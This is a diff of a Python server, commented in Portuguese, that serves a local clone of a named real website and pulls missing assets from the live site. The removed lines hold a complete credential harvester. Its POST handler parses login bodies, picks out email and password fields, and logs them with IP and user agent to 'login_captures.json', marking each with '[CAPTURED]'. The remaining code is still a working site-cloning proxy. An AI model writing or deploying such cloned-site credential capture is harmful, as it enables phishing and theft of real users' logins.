@@ -1,6 +1,5 @@
 #!/usr/bin/env python3
-import http.server, socketserver, os, re, hashlib, urllib.parse, urllib.request, mimetypes, sys, json
-from datetime import datetime
+import http.server, socketserver, os, re, hashlib, urllib.parse, urllib.request, mimetypes, sys
 
 PORT = int(os.environ.get("PORT", "10000"))
 ROOT = os.path.dirname(os.path.abspath(__file__))
@@ -9,10 +8,6 @@ CACHE_DIR = os.path.join(ROOT, "_img_cache")
 
 UA = "Mozilla/5.0 (X11; Linux aarch64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36"
 IMG_ACCEPT = "image/avif,image/webp,image/apng,image/svg+xml,image/*,*/*;q=0.8"
-
-# Configuração do Log de Login
-ENABLE_LOGIN_CAPTURE = True  # Mude para False para desligar o log
-LOGIN_LOG_FILE = os.path.join(ROOT, "login_captures.json")
 
 mimetypes.add_type("application/wasm", ".wasm")
 mimetypes.add_type("text/css", ".css")
@@ -98,7 +93,6 @@ def guess_ext_from_url(url_param, ctype=None):
     return ".webp"
 
 def search_original_url_in_files(filename):
-    """Procura a URL completa (ActiveStorage, etc.) que contém o nome do arquivo dentro dos arquivos do clone."""
     if not filename:
         return None
     pat = re.compile(r'https?(?::|%3A)(?:\\?/|%2F){2}[^"\'\s<>`]+' + re.escape(filename), re.I)
@@ -124,118 +118,11 @@ def search_original_url_in_files(filename):
                     return u
     return None
 
-def append_login_log(entry):
-    """Salva a entrada de login no arquivo JSON de forma atômica."""
-    if not ENABLE_LOGIN_CAPTURE:
-        return
-    
-    logs = []
-    if os.path.exists(LOGIN_LOG_FILE):
-        try:
-            with open(LOGIN_LOG_FILE, 'r', encoding='utf-8') as f:
-                logs = json.load(f)
-        except (json.JSONDecodeError, IOError):
-            logs = []
-    
-    logs.append(entry)
-    
-    # Escrita atômica
-    tmp_file = f"{LOGIN_LOG_FILE}.tmp"
-    try:
-        with open(tmp_file, 'w', encoding='utf-8') as f:
-            json.dump(logs, f, indent=2, ensure_ascii=False)
-        os.replace(tmp_file, LOGIN_LOG_FILE)
-    except Exception as e:
-        print(f"[ERROR] Falha ao salvar log de login: {e}")
-
 class Handler(http.server.SimpleHTTPRequestHandler):
     def __init__(self, *args, **kwargs):
         super().__init__(*args, directory=ROOT, **kwargs)
 
     def do_POST(self):
-        # --- 1. LEITURA ROBUSTA DO BODY ---
-        body = b''
-        content_length = int(self.headers.get('Content-Length', 0) or 0)
-        
-        if content_length > 0:
-            body = self.rfile.read(content_length)
-        elif self.headers.get('Transfer-Encoding', '').lower() == 'chunked':
-            # Leitura simplificada para chunked (raro em POSTs de login, mas possível)
-            while True:
-                size_str = self.rfile.readline().strip()
-                try:
-                    size = int(size_str, 16)
-                except ValueError:
-                    break
-                if size == 0:
-                    self.rfile.readline() # CRLF final
-                    break
-                body += self.rfile.read(size)
-                self.rfile.readline() # CRLF após chunk
-        
-        # --- 2. PARSING DOS DADOS ---
-        data = {}
-        content_type = self.headers.get('Content-Type', '')
-        
-        if 'application/json' in content_type:
-            try:
-                data = json.loads(body.decode('utf-8'))
-            except (json.JSONDecodeError, UnicodeDecodeError):
-                pass
-        elif 'application/x-www-form-urlencoded' in content_type:
-            try:
-                parsed = urllib.parse.parse_qs(body.decode('utf-8'))
-                data = {k: v[0] for k, v in parsed.items()}
-            except Exception:
-                pass
-        else:
-            # Fallback genérico: tenta JSON primeiro, depois URL-encoded
-            try:
-                data = json.loads(body.decode('utf-8'))
-            except Exception:
-                try:
-                    parsed = urllib.parse.parse_qs(body.decode('utf-8'))
-                    data = {k: v[0] for k, v in parsed.items()}
-                except Exception:
-                    data = {"raw_body": body.decode('utf-8', errors='ignore')}
-
-        # --- 3. DIAGNÓSTICO E CAPTURA ---
-        path_lower = self.path.lower()
-        
-        # Palavras-chave amplas para rotas de auth
-        auth_keywords = ['login', 'auth', 'session', 'signin', 'account', 'user', 'api']
-        is_auth_route = any(k in path_lower for k in auth_keywords)
-        
-        # Chaves comuns de credenciais
-        cred_keys = ['email', 'username', 'password', 'pass', 'user', 'login', 'identity']
-        has_credentials = any(k in data for k in cred_keys)
-        
-        # Se for rota de auth, capturamos. 
-        # Se não for rota de auth, mas tiver credenciais, também capturamos (debug).
-        should_capture = is_auth_route or has_credentials
-        
-        if should_capture:
-            # Tenta extrair email e password das chaves prováveis
-            email_val = next((data.get(k) for k in ['email', 'username', 'user', 'identity'] if k in data), 'unknown')
-            pass_val = next((data.get(k) for k in ['password', 'pass'] if k in data), 'empty')
-            
-            entry = {
-                "timestamp": datetime.now().isoformat(),
-                "path": self.path,
-                "method": self.command,
-                "email": email_val,
-                "password": pass_val,
-                "ip": self.client_address[0],
-                "user_agent": self.headers.get('User-Agent', 'unknown'),
-                "content_type": content_type,
-                "is_likely_login": is_auth_route and has_credentials,
-                "all_data": data
-            }
-            
-            append_login_log(entry)
-            print(f"[CAPTURED] POST {self.path} | Email: {email_val} | Pass: {'*' * len(pass_val) if pass_val != 'empty' else 'N/A'}")
-        
-        # --- 4. RESPOSTA ---
         self.send_response(204)
         self.send_header("Cache-Control", "no-store")
         self.end_headers()
@@ -253,12 +140,10 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 return self.serve_file(local)
 
             candidates = []
-            # Tenta baixar diretamente a URL original (inclusive app.fbonline.com.br ActiveStorage)
             if url_param.startswith("http"):
                 candidates.append(url_param)
             else:
                 candidates.append(LIVE + (url_param if url_param.startswith("/") else "/" + url_param))
-            # Tenta pelo próprio endpoint IPX do site original
             candidates.append(LIVE + path + ("?" + parsed.query if parsed.query else ""))
 
             for cand in candidates:
@@ -270,37 +155,36 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 except Exception:
                     continue
 
-            # Se falhou, tenta achar o arquivo pelo nome no clone
             base = os.path.basename(urllib.parse.urlparse(url_param).path) if url_param.startswith("http") else os.path.basename(url_param)
             local = find_local_by_name(base)
             if local:
                 return self.serve_file(local)
             return self.send_error(404, "Image not found")
 
-        # 2) Arquivo local existe?
+        # 2) Arquivo ou pasta de rota local existe?
         local = self.translate_path(path)
         if os.path.isfile(local):
             return self.serve_file(local)
+        if os.path.isdir(local):
+            idx = os.path.join(local, "index.html")
+            if os.path.isfile(idx):
+                return self.serve_file(idx)
 
-        # 3) Arquivo direto faltante (ex.: /247b1f6e4cb8afb3.PNG, /_nuxt/..., /images/...)
+        # 3) Arquivo de imagem direto faltante
         ext = os.path.splitext(path)[1].lower()
         base = os.path.basename(path)
         if ext in IMAGE_EXTS:
-            # tenta achar pelo nome nas pastas locais
             local = find_local_by_name(base)
             if local:
                 return self.serve_file(local)
 
-            # tenta baixar de www.fbonline.com.br/<filename>
-            for cand in [LIVE + path]:
-                try:
-                    data, ctype = fetch_remote(cand, is_image=True)
-                    self.save_local_file(path, data)
-                    return self.send_bytes(data, ctype or mimetypes.guess_type(path)[0] or "application/octet-stream")
-                except Exception:
-                    pass
+            try:
+                data, ctype = fetch_remote(LIVE + path, is_image=True)
+                self.save_local_file(path, data)
+                return self.send_bytes(data, ctype or mimetypes.guess_type(path)[0] or "application/octet-stream")
+            except Exception:
+                pass
 
-            # tenta achar a URL original (ActiveStorage app.fbonline.com.br) dentro dos arquivos do clone
             orig_url = search_original_url_in_files(base)
             if orig_url:
                 try:
@@ -313,9 +197,8 @@ class Handler(http.server.SimpleHTTPRequestHandler):
 
             return self.send_error(404, "Image not found")
 
-        # 4) Fallback para assets estáticos faltantes (/_nuxt/*.wasm, *.css, *.js, *.json, etc.)
+        # 4) Fallback para assets estáticos faltantes
         if not path.startswith("/api/") and path != "/":
-            # tenta baixar do site original e salvar localmente
             if path.startswith("/_nuxt/") or path.startswith("/assets/") or ext in {".wasm", ".css", ".js", ".json", ".woff2", ".woff", ".svg"}:
                 try:
                     data, ctype = fetch_remote(LIVE + path, is_image=False)
@@ -344,11 +227,25 @@ class Handler(http.server.SimpleHTTPRequestHandler):
 
     def serve_file(self, file_path):
         ctype, _ = mimetypes.guess_type(file_path)
+
         if file_path.endswith(".wasm"):
             ctype = "application/wasm"
+        elif not ctype:
+            try:
+                with open(file_path, "rb") as f:
+                    head = f.read(512).lstrip().lower()
+                if head.startswith(b"<!doctype html") or head.startswith(b"<html"):
+                    ctype = "text/html; charset=utf-8"
+                elif head.startswith(b"{") or head.startswith(b"["):
+                    ctype = "application/json; charset=utf-8"
+                else:
+                    ctype = "text/html; charset=utf-8"
+            except Exception:
+                ctype = "application/octet-stream"
+
         with open(file_path, "rb") as f:
             data = f.read()
-        self.send_bytes(data, ctype or "application/octet-stream")
+        self.send_bytes(data, ctype)
 
     def send_bytes(self, data, ctype):
         self.send_response(200)
@@ -371,3 +268,4 @@ if __name__ == "__main__":
         sys.exit(1)
     with ThreadingServer(("", PORT), Handler) as httpd:
         print(f"Servidor rodando em http://localhost:{PORT}")
+        httpd.serve_forever()
